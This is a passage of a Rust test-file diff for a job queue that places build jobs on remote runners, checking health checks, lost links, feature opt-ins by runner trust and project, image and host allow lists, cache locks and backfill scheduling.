@@ -1,0 +1,2050 @@
+use super::*;
+
+mod pure;
+
+use super::super::transport::{Channel, Channels, LinkError, Login, Transport};
+
+fn idle() -> Channels {
+    let c = || Channel::new(Box::new(tokio::io::sink()), Box::new(tokio::io::empty()));
+    Channels {
+        control: c(),
+        bulk_in: c(),
+        bulk_out: c(),
+    }
+}
+
+const IMG: &str = "img@sha256:aa";
+
+/// A queue whose job store is `DIR/runtime.db` (its other tables on DB, or none), whose one local slot a job holds
+/// when BUSY.
+fn test_queue(
+    dir: &std::path::Path,
+    db: Option<urdr::Handle>,
+    busy: bool,
+) -> (Arc<Queue>, mpsc::UnboundedReceiver<LinkEvent>) {
+    let (q, rx) = Queue::new(QueueCfg {
+        hub_id: "h".into(),
+        exec_root: dir.to_path_buf(),
+        local: LocalRunner::new(super::super::local::Admission::Fixed(1), dir),
+        db,
+        store: dir.join("runtime.db"),
+    });
+    if busy {
+        q.adopt("xbusy", Priority::P1, 100);
+    }
+    (q, rx)
+}
+
+fn remote(name: &str, grace_s: u64) -> RemoteRunner {
+    RemoteRunner {
+        os: Default::default(),
+        arch: "x86_64".into(),
+        name: name.into(),
+        trust: RunnerTrust::Mine,
+        accept: Accept::All,
+        grace_s,
+        image: Some(IMG.into()),
+    }
+}
+
+/// Runner NAME on a link that is fed by hand (what it is sent goes nowhere).
+fn add(q: &Arc<Queue>, name: &str, grace_s: u64) {
+    q.add_runner(
+        remote(name, grace_s),
+        Session::start(name, idle(), q.route(), q.link_events()),
+    );
+}
+
+fn frame(q: &Queue, runner: &str, f: Frame, now: u64) -> Vec<Outcome> {
+    q.on_link(
+        LinkEvent::Frame {
+            runner: runner.into(),
+            frame: f,
+        },
+        now,
+    )
+}
+
+fn hello(q: &Queue, runner: &str, linger: bool, now: u64) {
+    let f = Frame::HelloOk {
+        version: PROTO_VERSION,
+        bundle: String::new(),
+        hub_id: "h".into(),
+        runner_id: String::new(),
+        boot_id: String::new(),
+        linger,
+        attempts: vec![],
+        missing: vec![],
+    };
+    frame(q, runner, f, now);
+}
+
+fn ready(q: &Queue, runner: &str, free_mib: i64, slots: &[String], images: &[&str], now: u64) {
+    let f = Frame::Ready {
+        free_mib,
+        mem_available_mib: 7000,
+        free_cpu: 8.0,
+        psi: Default::default(),
+        running: vec![],
+        slots: slots.to_vec(),
+        images: images.iter().map(|i| i.to_string()).collect(),
+        on_battery: false,
+    };
+    frame(q, runner, f, now);
+}
+
+/// Job ID (its command `make ID`, so each job has its own history key) of priority OWN needing MEM_MIN MiB; any
+/// job may leave this machine.
+fn job(id: &str, own: Priority, mem_min: u64) -> Submit {
+    let mut spec = blank_spec(id);
+    spec.command = vec!["make".into(), id.into()];
+    spec.mem_mib = Range {
+        min: mem_min,
+        max: mem_min.max(4096),
+    };
+    Submit {
+        id: id.into(),
+        session: Some("s1".into()),
+        own,
+        spec,
+        place: Placement {
+            send: SendMode::All,
+            image: Some(IMG.into()),
+            ..Placement::default()
+        },
+        pending: Value::Null,
+        inputs: None,
+    }
+}
+
+fn current(q: &Queue, id: &str) -> JobRef {
+    let st = q.lock();
+    let (attempt, a) = st.attempts.current(id).expect("an attempt");
+    JobRef {
+        job: id.into(),
+        attempt,
+        nonce: a.nonce,
+    }
+}
+
+fn admitted(q: &Queue, runner: &str, r: &JobRef, reserve_mib: u64, now: u64) {
+    let grant = forseti::Grant {
+        cores: 1,
+        mem_cap_mib: reserve_mib,
+        reserve_mib,
+    };
+    frame(
+        q,
+        runner,
+        Frame::Admit {
+            r: r.clone(),
+            grant,
+        },
+        now,
+    );
+}
+
+fn started(q: &Queue, runner: &str, r: &JobRef, now: u64) {
+    let f = Frame::Started {
+        r: r.clone(),
+        unit: "u".into(),
+        at: now,
+    };
+    frame(q, runner, f, now);
+}
+
+fn lost(q: &Queue, runner: &str, now: u64) -> Vec<Outcome> {
+    q.on_link(
+        LinkEvent::Lost {
+            runner: runner.into(),
+            why: "test".into(),
+        },
+        now,
+    )
+}
+
+/// The canary of runner NAME's health check now, if it has one.
+fn canary_of(q: &Queue, name: &str) -> Option<String> {
+    q.lock().runners[name].check.as_ref()?.canary.clone()
+}
+
+// [D] pure (links fed by hand; the org hub, 2026-11-28 06:22): a link lost while the health check's canary runs is
+// no verdict on the runner: the check is dropped, never a strike or a bench, and a fresh one starts on the new
+// link, whose pass returns the runner checked with no strikes
+#[test]
+fn a_link_lost_during_the_check_abandons_it_and_the_next_passes() {
+    saman::block_on_current(async move {
+        let dir = tempfile::tempdir().unwrap();
+        let (q, _rx) = test_queue(dir.path(), None, true);
+        add(&q, "r1", 600);
+        hello(&q, "r1", true, 100);
+        ready(&q, "r1", 8000, &[], &[], 100);
+        q.check_now("r1");
+        q.tick(100);
+        let first = canary_of(&q, "r1").expect("the check's canary is offered");
+        let a = current(&q, &first);
+        admitted(&q, "r1", &a, 256, 101);
+        started(&q, "r1", &a, 101);
+        lost(&q, "r1", 105);
+        // the redial: a new link a few seconds later
+        hello(&q, "r1", true, 110);
+        ready(&q, "r1", 8000, &[], &[], 110);
+        q.tick(110);
+        let second = canary_of(&q, "r1").unwrap_or_default();
+        assert_ne!(second, first, "a fresh check on the new link");
+        let probe = Frame::ProbeResult {
+            facts: Some(sleipnir::proto::Facts {
+                disk_free_gb: 100,
+                ..Default::default()
+            }),
+            missing: vec![],
+            limits: None,
+            features: vec![],
+            mem_available_mib: 8192,
+        };
+        frame(&q, "r1", probe, 111);
+        q.on_link(
+            LinkEvent::Clock {
+                runner: "r1".into(),
+                skew: health::Skew {
+                    ms: 0,
+                    within_ms: 5,
+                },
+            },
+            111,
+        );
+        if !second.is_empty() {
+            let b = current(&q, &second);
+            admitted(&q, "r1", &b, 256, 111);
+            started(&q, "r1", &b, 111);
+            frame(
+                &q,
+                "r1",
+                Frame::Finished {
+                    r: b,
+                    result: json!({"verdict": "Pass"}),
+                },
+                112,
+            );
+        }
+        // judged by now, the old check too had it stayed (its wait is over)
+        q.tick(112 + health::CHECK_WAIT_S);
+        let r1 = q.runner("r1").unwrap();
+        assert_eq!((r1.strikes, r1.state.as_str()), (0, "ready"), "{r1:?}");
+        assert!(
+            r1.checked.is_some(),
+            "the check on the new link passed: {r1:?}"
+        );
+    })
+}
+
+// [D] pure (a link fed by hand, runtime.db in a folder): once its runner says `started`, the attempt is kept
+// `running` in runtime.db, not `offered`
+#[test]
+fn a_started_attempt_is_kept_running_in_runtime_db() {
+    saman::block_on_current(async move {
+        let dir = tempfile::tempdir().unwrap();
+        let (_store, db) = crate::runtime_db::open(dir.path()).unwrap();
+        let (q, _rx) = test_queue(dir.path(), Some(db.clone()), true);
+        add(&q, "r1", 600);
+        hello(&q, "r1", true, 100);
+        q.submit(job("x1", Priority::P3, 64), 100);
+        q.tick(100);
+        let r = current(&q, "x1");
+        admitted(&q, "r1", &r, 64, 101);
+        started(&q, "r1", &r, 102);
+        q.flush().await;
+        let state: String = db
+                .read(|c| {
+                    Ok(c.query_row(
+                        "select json_extract(body, '$.state.state') from attempt where job = 'x1' and n = 1",
+                        [],
+                        |r| r.get(0),
+                    )?)
+                })
+                .await
+                .unwrap();
+        assert_eq!(state, "running");
+    })
+}
+
+// [D] pure (a link fed by hand): a `hello` without linger says the runner's jobs end with its link, so a lost link
+// requeues its attempt at once; a later `hello` with linger gives the registry's grace back, and the next lost
+// link only detaches the attempt
+#[test]
+fn a_hello_without_linger_ends_its_attempts_with_the_link() {
+    saman::block_on_current(async move {
+        let dir = tempfile::tempdir().unwrap();
+        let (q, _rx) = test_queue(dir.path(), None, true);
+        add(&q, "r1", 600);
+        hello(&q, "r1", false, 100);
+        q.submit(job("x1", Priority::P3, 64), 100);
+        q.tick(100);
+        let r = current(&q, "x1");
+        started(&q, "r1", &r, 101);
+        lost(&q, "r1", 110);
+        let row = q.row("x1").unwrap();
+        assert_eq!(row.machine, None, "{row:?}");
+        assert_eq!(
+            row.waiting.as_deref(),
+            Some("back in the queue: its runner was lost")
+        );
+        assert!(q.set_session(
+            "r1",
+            Session::start("r1", idle(), q.route(), q.link_events())
+        ));
+        hello(&q, "r1", true, 120);
+        q.tick(120);
+        let r = current(&q, "x1");
+        assert_eq!(r.attempt, 2);
+        started(&q, "r1", &r, 121);
+        lost(&q, "r1", 130);
+        let row = q.row("x1").unwrap();
+        assert_eq!(
+            (row.machine.as_deref(), row.attempt),
+            (Some("r1"), Some(2)),
+            "{row:?}"
+        );
+        let st = q.lock();
+        let a = st.attempts.attempt("x1", 2).unwrap();
+        assert!(
+            matches!(a.state, attempts::AttemptState::Detached { .. }),
+            "{a:?}"
+        );
+    })
+}
+
+/// A Mac runner `m1` running a job, whose last `ready` said ON_BATTERY; then its link is lost.
+fn mac_goes_quiet(on_battery: bool) -> (tempfile::TempDir, Arc<Queue>) {
+    let dir = tempfile::tempdir().unwrap();
+    let (q, _rx) = test_queue(dir.path(), None, true);
+    q.add_runner(
+        RemoteRunner {
+            os: Os::Macos,
+            image: None,
+            ..remote("m1", 600)
+        },
+        Session::start("m1", idle(), q.route(), q.link_events()),
+    );
+    hello(&q, "m1", true, 100);
+    let f = Frame::Ready {
+        free_mib: 8192,
+        mem_available_mib: 8192,
+        free_cpu: 8.0,
+        psi: Default::default(),
+        running: vec![],
+        slots: vec![],
+        images: vec![],
+        on_battery,
+    };
+    frame(&q, "m1", f, 100);
+    let mut s = job("x1", Priority::P3, 64);
+    s.spec.os = Os::Macos;
+    s.place.image = None;
+    q.submit(s, 100);
+    q.tick(100);
+    let r = current(&q, "x1");
+    started(&q, "m1", &r, 101);
+    lost(&q, "m1", 110);
+    (dir, q)
+}
+
+// [D] pure: a Mac job needing a Homebrew package or a toolchain no Mac runner has waits, and its reason is the
+// user's line to fix it (the runner user never installs into Homebrew) and the check that installs the toolchain
+#[test]
+fn a_job_needing_a_missing_package_waits_with_the_install_line() {
+    saman::block_on_current(async move {
+        let dir = tempfile::tempdir().unwrap();
+        let (q, _rx) = test_queue(dir.path(), None, true);
+        q.add_runner(
+            RemoteRunner {
+                os: Os::Macos,
+                image: None,
+                ..remote("m1", 600)
+            },
+            Session::start("m1", idle(), q.route(), q.link_events()),
+        );
+        hello(&q, "m1", true, 100);
+        assert_eq!(q.available_mib("m1"), None);
+        ready(&q, "m1", 8192, &[], &[], 100);
+        // what the runner list counts the room for jobs from
+        assert_eq!(q.available_mib("m1"), Some(7000));
+        let mut s = job("x1", Priority::P3, 64);
+        s.spec.os = Os::Macos;
+        s.spec.features = vec!["brew:cmake@3.31".into(), "tool:rust@1.95".into()];
+        s.place.image = None;
+        q.submit(s, 100);
+        q.tick(100);
+        let row = q.row("x1").unwrap();
+        assert_eq!(row.machine, None, "{row:?}");
+        let why = row.waiting.unwrap_or_default();
+        assert!(why.contains("brew install cmake"), "{why}");
+        assert!(
+            why.contains("`drgnx runner check` on the Mac installs the toolchains"),
+            "{why}"
+        );
+    })
+}
+
+// [D] pure: a Linux runner has the features its probe offered, not the job's: a `gpu` job is
+// not placed on a runner whose probe lacks it, and is once its probe offers it
+#[test]
+fn a_linux_runner_has_only_its_probes_features() {
+    saman::block_on_current(async move {
+        let feature = "gpu";
+        {
+            let dir = tempfile::tempdir().unwrap();
+            let (q, _rx) = test_queue(dir.path(), None, true);
+            add(&q, "r1", 600);
+            hello(&q, "r1", true, 100);
+            let probe = |features: &[&str]| Frame::ProbeResult {
+                facts: None,
+                missing: vec![],
+                limits: None,
+                features: features.iter().map(|f| f.to_string()).collect(),
+                mem_available_mib: 16_384,
+            };
+            frame(&q, "r1", probe(&["podman"]), 100);
+            let mut s = job("x1", Priority::P3, 64);
+            s.spec.features = vec![feature.into()];
+            q.submit(s, 100);
+            q.tick(100);
+            let row = q.row("x1").unwrap();
+            assert_eq!(row.machine, None, "{feature}: {row:?}");
+            frame(&q, "r1", probe(&["podman", feature]), 101);
+            q.tick(101);
+            let row = q.row("x1").unwrap();
+            assert_eq!(row.machine.as_deref(), Some("r1"), "{feature}: {row:?}");
+        }
+    })
+}
+
+/// A queue with runner `r1` whose probe found PROBED, and a job `x1` of project "drgnx" that needs FEATURES; the
+/// machine here is busy, so the runner is the only place the job can go.
+fn feature_queue(
+    probed: &[&str],
+    features: &[&str],
+    project: &str,
+) -> (tempfile::TempDir, Arc<Queue>) {
+    let dir = tempfile::tempdir().unwrap();
+    let (q, _rx) = test_queue(dir.path(), None, true);
+    add(&q, "r1", 600);
+    hello(&q, "r1", true, 100);
+    let probe = Frame::ProbeResult {
+        facts: None,
+        missing: vec![],
+        limits: None,
+        features: probed.iter().map(|f| f.to_string()).collect(),
+        mem_available_mib: 16_384,
+    };
+    frame(&q, "r1", probe, 100);
+    let mut s = job("x1", Priority::P3, 64);
+    s.spec.features = features.iter().map(|f| f.to_string()).collect();
+    s.spec.project = ProjectId::from(project);
+    q.submit(s, 100);
+    (dir, q)
+}
+
+// [D] pure (Task 33): a job no machine can take for a missing device waits saying, per machine, what is missing
+#[test]
+fn a_job_waits_naming_the_missing_device_per_runner() {
+    saman::block_on_current(async move {
+        let (_d, q) = feature_queue(&["podman"], &["kvm"], "drgnx");
+        q.tick(100);
+        let waiting = q.row("x1").unwrap().waiting.unwrap_or_default();
+        assert!(waiting.contains("r1: no /dev/kvm"), "{waiting}");
+    })
+}
+
+fn enable(q: &Queue, rows: &[(Feature, &str)]) {
+    q.set_enabled(
+        "r1",
+        rows.iter()
+            .map(|(f, p)| (*f, ProjectId::from(*p)))
+            .collect(),
+    );
+}
+
+fn placed(q: &Queue, now: u64) -> Option<String> {
+    q.tick(now);
+    q.row("x1").unwrap().machine
+}
+
+// [D] pure: a job whose tree is in no registered project never goes to a runner, even one that is free while this
+// machine is busy: it waits saying why; the same job of a registered project goes
+#[test]
+fn an_unregistered_job_waits_as_not_registered() {
+    saman::block_on_current(async move {
+        let dir = tempfile::tempdir().unwrap();
+        let (q, _rx) = test_queue(dir.path(), None, true);
+        add(&q, "r1", 600);
+        hello(&q, "r1", true, 100);
+        let mut s = job("x1", Priority::P3, 64);
+        s.place.unregistered = Some("its tree is in no registered project".into());
+        q.submit(s, 100);
+        assert_eq!(placed(&q, 100), None);
+        assert_eq!(
+            q.row("x1").unwrap().waiting.as_deref(),
+            Some("its tree is in no registered project")
+        );
+        let mut s = job("x2", Priority::P3, 64);
+        s.spec.project = ProjectId::from("p1");
+        q.submit(s, 101);
+        q.tick(101);
+        assert_eq!(q.row("x2").unwrap().machine.as_deref(), Some("r1"));
+    });
+}
+
+// [D] pure: an opt-in feature (`render`, with the GPU its probe found) is offered to a job of the project it was
+// enabled for, on a `mine` runner only; the same enabling on `my-cloud` or `shared` offers nothing
+#[test]
+fn a_feature_is_offered_only_when_enabled_on_a_mine_runner() {
+    saman::block_on_current(async move {
+        let (_d, q) = feature_queue(&["podman", "gpu"], &["render"], "drgnx");
+        assert_eq!(placed(&q, 100), None, "nothing enabled");
+        enable(&q, &[(Feature::Render, "drgnx")]);
+        for trust in [RunnerTrust::MyCloud, RunnerTrust::Shared] {
+            q.set_runner("r1", trust, Accept::All);
+            assert_eq!(placed(&q, 101), None, "{trust:?}");
+        }
+        q.set_runner("r1", RunnerTrust::Mine, Accept::All);
+        assert_eq!(placed(&q, 102).as_deref(), Some("r1"));
+    })
+}
+
+// [D] pure: an opt-in for one project does not reach a job of another (the waiting reason is `features`)
+#[test]
+fn an_opt_in_for_one_project_refuses_another() {
+    saman::block_on_current(async move {
+        let (_d, q) = feature_queue(&["podman", "gpu"], &["render"], "b");
+        enable(&q, &[(Feature::Render, "a")]);
+        assert_eq!(placed(&q, 100), None);
+        enable(&q, &[(Feature::Render, "a"), (Feature::Render, "b")]);
+        assert_eq!(placed(&q, 101).as_deref(), Some("r1"));
+    })
+}
+
+// [D] pure: `kvm` on a `my-cloud` runner (a `shared` one takes no private job at all) needs the hub's opt-in and the runner's own, both naming the job's project
+#[test]
+fn kvm_on_a_shared_runner_needs_both_opt_ins() {
+    saman::block_on_current(async move {
+        // the hub's opt-in only
+        let (_d, q) = feature_queue(&["podman", "kvm"], &["kvm"], "drgnx");
+        q.set_runner("r1", RunnerTrust::MyCloud, Accept::All);
+        enable(&q, &[(Feature::Kvm, "drgnx")]);
+        assert_eq!(placed(&q, 100), None, "hub only");
+        // the runner's only
+        let (_d, q) = feature_queue(&["podman", "kvm", "kvm-for:drgnx"], &["kvm"], "drgnx");
+        q.set_runner("r1", RunnerTrust::MyCloud, Accept::All);
+        assert_eq!(placed(&q, 100), None, "runner only");
+        // the runner's names another project
+        let (_d, q) = feature_queue(&["podman", "kvm", "kvm-for:other"], &["kvm"], "drgnx");
+        q.set_runner("r1", RunnerTrust::MyCloud, Accept::All);
+        enable(&q, &[(Feature::Kvm, "drgnx")]);
+        assert_eq!(
+            placed(&q, 100),
+            None,
+            "the runner's opt-in is for another project"
+        );
+        // both
+        let (_d, q) = feature_queue(&["podman", "kvm", "kvm-for:drgnx"], &["kvm"], "drgnx");
+        q.set_runner("r1", RunnerTrust::MyCloud, Accept::All);
+        enable(&q, &[(Feature::Kvm, "drgnx")]);
+        assert_eq!(placed(&q, 100).as_deref(), Some("r1"), "both");
+    })
+}
+
+// [D] pure: on a `mine` runner `kvm` is a probe fact, offered to any project with nothing enabled
+#[test]
+fn kvm_on_a_mine_runner_is_a_probe_fact() {
+    saman::block_on_current(async move {
+        let (_d, q) = feature_queue(&["podman", "kvm"], &["kvm"], "anything");
+        assert_eq!(placed(&q, 100).as_deref(), Some("r1"));
+    })
+}
+
+// [D] pure: a job that needs `udmabuf` is not placed on a runner whose probe found the device until the user
+// enables it for the job's project
+#[test]
+fn a_job_needing_an_unoffered_feature_waits_as_features() {
+    saman::block_on_current(async move {
+        let (_d, q) = feature_queue(&["podman", "udmabuf"], &["udmabuf"], "drgnx");
+        assert_eq!(placed(&q, 100), None);
+        enable(&q, &[(Feature::Udmabuf, "drgnx")]);
+        assert_eq!(placed(&q, 101).as_deref(), Some("r1"));
+    })
+}
+
+// [D] pure: a job that pulls an image digest its project has not allowed waits `not allowed` with the command that
+// allows it; allowing it (or its index) places it; another project's list does not help
+#[test]
+fn an_image_not_on_the_list_waits_not_allowed_with_a_card() {
+    saman::block_on_current(async move {
+        let dir = tempfile::tempdir().unwrap();
+        let (q, _rx) = test_queue(dir.path(), None, true);
+        add(&q, "r1", 600);
+        hello(&q, "r1", true, 100);
+        let (plat, idx) = (
+            format!("sha256:{}", "c".repeat(64)),
+            format!("sha256:{}", "d".repeat(64)),
+        );
+        let mut s = job("x1", Priority::P3, 64);
+        s.spec.project = ProjectId::from("drgnx");
+        s.spec.derived.build = Some(forseti::ArtifactBuild {
+            kind: "image".into(),
+            key: forseti::ArtifactKey("a".repeat(64)),
+            name: "ci".into(),
+            steps: vec![],
+            keep: None,
+            image: Some(forseti::ImageBuild {
+                containerfile: "Containerfile".into(),
+                context: ".".into(),
+                repo: "registry.example/img".into(),
+                digest: Some(plat.clone()),
+                index: Some(idx.clone()),
+                allow: vec![],
+            }),
+        });
+        q.submit(s, 100);
+        assert_eq!(placed(&q, 100), None);
+        let why = q.row("x1").unwrap().waiting.unwrap();
+        assert!(
+            why.contains(&plat) && why.contains(&format!("drgnx jobs allow drgnx image {plat}")),
+            "{why}"
+        );
+        q.set_allow(&ProjectId::from("other"), "image", &idx, true)
+            .unwrap();
+        assert_eq!(placed(&q, 101), None, "another project's list");
+        q.set_allow(&ProjectId::from("drgnx"), "image", &idx, true)
+            .unwrap();
+        assert_eq!(
+            placed(&q, 102).as_deref(),
+            Some("r1"),
+            "the index allows its platform"
+        );
+    })
+}
+
+// [D] pure (Task 32): a `host` stage waits `not allowed`, naming the command that allows it, until its project's
+// `host` list has the stage; another project's list does not help; then only a `mine` runner takes it
+#[test]
+fn a_host_stage_without_the_allow_waits_not_allowed() {
+    saman::block_on_current(async move {
+        let dir = tempfile::tempdir().unwrap();
+        let (q, _rx) = test_queue(dir.path(), None, true);
+        add(&q, "r1", 600);
+        hello(&q, "r1", true, 100);
+        let mut s = job("x1", Priority::P3, 64);
+        s.spec.project = ProjectId::from("drgnx");
+        s.spec.name = "bench".into();
+        s.spec.derived.host = true;
+        // the allow names the stage as it is now (its command and environment), not the bare name
+        let value = host_value(&s.spec);
+        assert!(value.starts_with("bench@"), "{value}");
+        q.submit(s, 100);
+        assert_eq!(placed(&q, 100), None);
+        let why = q.row("x1").unwrap().waiting.unwrap();
+        assert!(
+            why.contains(&format!("drgnx jobs allow drgnx host {value}")),
+            "{why}"
+        );
+        q.set_allow(&ProjectId::from("drgnx"), "host", "bench", true)
+            .unwrap();
+        assert_eq!(placed(&q, 100), None, "a bare stage name allows nothing");
+        q.set_allow(&ProjectId::from("other"), "host", &value, true)
+            .unwrap();
+        assert_eq!(placed(&q, 101), None, "another project's list");
+        q.set_allow(&ProjectId::from("drgnx"), "host", &value, true)
+            .unwrap();
+        q.set_runner("r1", RunnerTrust::MyCloud, Accept::All);
+        assert_eq!(placed(&q, 102), None, "not a `mine` runner");
+        let why = q.row("x1").unwrap().waiting.unwrap();
+        assert!(why.contains("your own runners"), "{why}");
+        q.set_runner("r1", RunnerTrust::Mine, Accept::All);
+        assert_eq!(placed(&q, 103).as_deref(), Some("r1"));
+    })
+}
+
+// [D] pure: a second job naming a `locked` cache of the same project and role waits as `state`, holding nothing,
+// while the first runs; a `shared` cache and a locked cache of another role never make it wait
+#[test]
+fn a_locked_cache_makes_the_second_job_wait_as_state() {
+    saman::block_on_current(async move {
+        let dir = tempfile::tempdir().unwrap();
+        let (q, _rx) = test_queue(dir.path(), None, true);
+        add(&q, "r1", 600);
+        hello(&q, "r1", true, 100);
+        let cache = |sharing| forseti::CacheSpec {
+            name: "cc".into(),
+            inside: "/cc".into(),
+            kind: None,
+            sharing,
+            budget_gib: None,
+            env: vec![],
+            readonly_env: vec![],
+        };
+        let with = |id: &str, sharing, role| {
+            let mut s = job(id, Priority::P3, 64);
+            s.spec.project = ProjectId::from("p1");
+            s.spec.role = role;
+            s.spec.derived.caches = vec![cache(sharing)];
+            s
+        };
+        q.submit(
+            with("x1", forseti::Sharing::Locked, forseti::Role::Gate),
+            100,
+        );
+        q.tick(100);
+        assert!(q.row("x1").unwrap().machine.is_some());
+        q.submit(
+            with("x2", forseti::Sharing::Locked, forseti::Role::Gate),
+            101,
+        );
+        q.submit(
+            with("x3", forseti::Sharing::Shared, forseti::Role::Gate),
+            101,
+        );
+        q.submit(
+            with("x4", forseti::Sharing::Locked, forseti::Role::Author),
+            101,
+        );
+        q.tick(101);
+        let why = q.row("x2").unwrap().waiting.unwrap_or_default();
+        assert!(
+            q.row("x2").unwrap().machine.is_none()
+                && why.contains("cache/p1/gate/cc")
+                && why.contains("held by job x1"),
+            "{why}"
+        );
+        assert!(q.row("x3").unwrap().machine.is_some(), "shared never waits");
+        assert!(q.row("x4").unwrap().machine.is_some(), "another role");
+    })
+}
+
+// [D] pure: `ptrace` is offered only by a `mine` runner whose user enabled it for the job's project; a shared or
+// my-cloud runner never offers it, even if the opt-in row is there
+#[test]
+fn ptrace_is_offered_only_on_mine_for_its_project() {
+    saman::block_on_current(async move {
+        let (_d, q) = feature_queue(&["podman"], &["ptrace"], "drgnx");
+        assert_eq!(placed(&q, 100), None, "not enabled");
+        enable(&q, &[(Feature::Ptrace, "other")]);
+        assert_eq!(placed(&q, 101), None, "another project's opt-in");
+        enable(&q, &[(Feature::Ptrace, "drgnx")]);
+        assert_eq!(placed(&q, 102).as_deref(), Some("r1"));
+        for t in [RunnerTrust::MyCloud, RunnerTrust::Shared] {
+            let (_d, q) = feature_queue(&["podman"], &["ptrace"], "drgnx");
+            q.set_runner("r1", t, Accept::All);
+            enable(&q, &[(Feature::Ptrace, "drgnx")]);
+            assert_eq!(placed(&q, 100), None, "{t:?}");
+        }
+    })
+}
+
+// [D] pure: a Mac whose last `ready` said it ran on battery is `sleeping` when it goes quiet (a lid closed), not
+// `unreachable`: its attempt stays detached for the grace, and the lost link is no strike
+#[test]
+fn a_mac_on_battery_that_goes_quiet_is_sleeping() {
+    saman::block_on_current(async move {
+        let (_dir, q) = mac_goes_quiet(true);
+        let row = q.runner("m1").unwrap();
+        assert_eq!(
+            (row.state.as_str(), row.strikes),
+            ("sleeping", 0),
+            "{row:?}"
+        );
+        let st = q.lock();
+        let a = st.attempts.attempt("x1", 1).unwrap();
+        assert!(
+            matches!(a.state, attempts::AttemptState::Detached { .. }),
+            "{a:?}"
+        );
+    })
+}
+
+// [D] pure: on mains power the same silence is a lost link, as on Linux
+#[test]
+fn a_mac_on_mains_that_goes_quiet_is_unreachable() {
+    saman::block_on_current(async move {
+        let (_dir, q) = mac_goes_quiet(false);
+        let row = q.runner("m1").unwrap();
+        assert_eq!(row.state, "unreachable", "{row:?}");
+    })
+}
+
+// [D] pure: a runner's job gets the hosts its network grant reaches in its `start`, for its proxy there
+#[test]
+fn a_runner_job_gets_its_grants_hosts() {
+    saman::block_on_current(async move {
+        let dir = tempfile::tempdir().unwrap();
+        let (q, _rx) = test_queue(dir.path(), None, true);
+        add(&q, "r1", 600);
+        hello(&q, "r1", true, 100);
+        let mut s = job("x1", Priority::P3, 64);
+        s.place.net_hosts = vec!["crates.io:443".into()];
+        q.submit(s, 100);
+        q.tick(100);
+        let r = current(&q, "x1");
+        let st = q.lock();
+        let Frame::Start { net_hosts, .. } = Queue::start_frame(&st, "r1", &r) else {
+            panic!("not a start");
+        };
+        assert_eq!(net_hosts, vec!["crates.io:443".to_string()]);
+    })
+}
+
+/// A transport whose every dial fails with its error.
+struct Refusing(LinkError);
+
+impl Transport for Refusing {
+    fn open<'a>(
+        &'a self,
+        _: &'a super::super::RunnerCfg,
+    ) -> mimir::BoxFuture<'a, Result<Channels, LinkError>> {
+        Box::pin(async move { Err(self.0.clone()) })
+    }
+    fn round_trip<'a>(&'a self, _: &'a str) -> mimir::BoxFuture<'a, Result<Duration, LinkError>> {
+        Box::pin(async move { Err(LinkError::Lost) })
+    }
+    fn replace_master<'a>(&'a self, _: &'a str) -> mimir::BoxFuture<'a, Result<(), LinkError>> {
+        Box::pin(async move { Err(LinkError::Lost) })
+    }
+    fn stop<'a>(&'a self, _: &'a str) -> mimir::BoxFuture<'a, ()> {
+        Box::pin(async {})
+    }
+}
+
+// [D] pure (a transport that refuses): a dial refused for a changed host key, or for a login the user must do,
+// puts the runner in `needs a login` with the command its card shows, and placement passes it by; a lost link on
+// its own does not; the runner's next `hello` puts it back
+#[test]
+fn a_changed_host_key_puts_the_runner_in_needs_login() {
+    saman::block_on_current(async move {
+        let dir = tempfile::tempdir().unwrap();
+        let (q, _rx) = test_queue(dir.path(), None, true);
+        add(&q, "r1", 600);
+        hello(&q, "r1", true, 100);
+        let cfg = super::super::RunnerCfg {
+            name: "r1".into(),
+            host: "r1.example".into(),
+            linger: true,
+            cloud: None,
+            remote: super::super::Remote {
+                control: vec!["serve".into()],
+                bulk_in: vec!["cat".into()],
+                bulk_out: vec!["cat".into()],
+            },
+        };
+        for e in [
+            LinkError::HostKeyChanged,
+            LinkError::NeedsLogin(Login::Passphrase),
+        ] {
+            hello(&q, "r1", true, 100);
+            assert_eq!(
+                q.dial(&Refusing(e.clone()), &cfg, remote("r1", 600)).await,
+                Err(e.clone())
+            );
+            assert_eq!(
+                q.runner("r1").unwrap().state,
+                "needs a login: ssh r1.example true",
+                "{e}"
+            );
+        }
+        q.submit(job("x1", Priority::P3, 64), 100);
+        q.tick(100);
+        assert_eq!(q.row("x1").unwrap().machine, None);
+        hello(&q, "r1", true, 110);
+        assert_eq!(q.runner("r1").unwrap().state, "ready");
+        assert_eq!(
+            q.dial(&Refusing(LinkError::Lost), &cfg, remote("r1", 600))
+                .await,
+            Err(LinkError::Lost)
+        );
+        assert_eq!(q.runner("r1").unwrap().state, "ready");
+    })
+}
+
+// [D] pure (links fed by hand): the head (priority 1, 3,500 MiB) fits no machine now (r1 has 1,000 MiB free), so
+// it reserves r1 from when r1's running job is expected to end (+300 s). A priority-4 job expected to take 10
+// minutes would still run then, and waits for the head; one whose runs took 100 s ends first and backfills r1
+#[test]
+fn the_head_reserves_a_runner_and_a_short_job_backfills_it() {
+    saman::block_on_current(async move {
+        let dir = tempfile::tempdir().unwrap();
+        let (q, _rx) = test_queue(dir.path(), None, true);
+        add(&q, "r1", 600);
+        hello(&q, "r1", true, 100);
+        ready(&q, "r1", 8000, &[], &[], 100);
+        q.submit(job("xa", Priority::P4, 3000), 100);
+        q.tick(100);
+        let a = current(&q, "xa");
+        admitted(&q, "r1", &a, 3000, 100);
+        started(&q, "r1", &a, 100);
+        ready(&q, "r1", 1000, &[], &[], 400);
+        let short = job("xs2", Priority::P4, 512);
+        {
+            let mut st = q.lock();
+            let ran = json!({"verdict": "Pass", "wall_s": 100.0});
+            q.record_run(&mut st, &short.spec, "r1", &ran, 50);
+        }
+        q.submit(job("xh", Priority::P1, 3500), 400);
+        // the order reads history, so xs2 (100 s) is placed before xs; xs is small enough to fit after it, so only
+        // the head's room keeps it waiting
+        q.submit(job("xs", Priority::P4, 256), 400);
+        q.submit(short, 400);
+        q.tick(400);
+        let row = |id: &str| q.row(id).unwrap();
+        assert_eq!(row("xh").machine, None, "{:?}", row("xh"));
+        assert_eq!(row("xs").machine, None, "{:?}", row("xs"));
+        assert_eq!(
+            row("xs").waiting.as_deref(),
+            Some("room is kept for job xh")
+        );
+        assert_eq!(row("xs2").machine.as_deref(), Some("r1"));
+    })
+}
+
+/// A runner whose control channel the test reads, and the end it would answer on (held, so its link stays up).
+fn add_heard(
+    q: &Arc<Queue>,
+    name: &str,
+) -> (
+    tokio::io::Lines<tokio::io::BufReader<tokio::io::DuplexStream>>,
+    tokio::io::DuplexStream,
+) {
+    let (hub_tx, heard) = tokio::io::duplex(1 << 20);
